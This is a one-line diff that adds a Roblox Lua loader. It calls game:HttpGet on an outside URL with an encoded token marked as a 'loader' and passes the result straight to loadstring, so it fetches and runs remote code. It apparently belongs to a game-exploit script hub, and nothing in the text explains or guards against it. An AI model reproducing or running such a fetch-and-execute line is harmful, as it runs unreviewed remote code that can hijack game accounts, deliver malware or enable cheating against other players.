@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjUyM2I5ZGVmLWEwZWUtNDFkZi1hMmI3LWRmYzAyMjY5MjdkNSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
